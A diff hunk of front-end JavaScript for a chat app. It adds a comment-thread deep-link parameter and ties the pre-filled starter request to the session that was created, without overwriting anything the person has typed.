@@ -14766,12 +14939,21 @@ if (_recoveredDraftAttachments.length) {
   // conversation.
   const _agentSlug = _takeAgentSlugFromUrl();
   const _artifactId = _takeArtifactIdFromUrl();
+  // `&comment=<thread id>` — "Incorporate into a new version" on an open
+  // comment: the same session, a different pre-filled (never sent) request.
+  const _foldCommentId = _takeFoldCommentIdFromUrl();
   if ((_agentSlug || _artifactId) && !currentChatId && !_hadInitialSession) {
     hideCapabilities();
+    // Captured before `newChat` starts: anything typed or sent during its
+    // awaits moves the composer's input generation, and the prefill below
+    // then stands down instead of overwriting the person's conversation.
+    const _composerGenAtStart = _composerInputGen;
     newChat(_artifactId ? null : _agentSlug || null, _artifactId || null)
       // The conversation is open and its "Discussing" line drawn (from the
       // created row); offer the first question without sending it.
-      .then(() => { if (_artifactId && currentChatId) _prefillArtifactStarter(); })
+      // Pinned to the session `newChat` created, not to whatever is current
+      // once its awaits settle — the reader may have opened another chat.
+      .then((sessionId) => { if (_artifactId && sessionId) _prefillArtifactStarter(_artifactId, _foldCommentId, sessionId, _composerGenAtStart); })
       .catch((err) => {
         console.error("chat: could not start a session for this deep link", err);
         if (!handleExpiredSession(err) && window.appToast) {
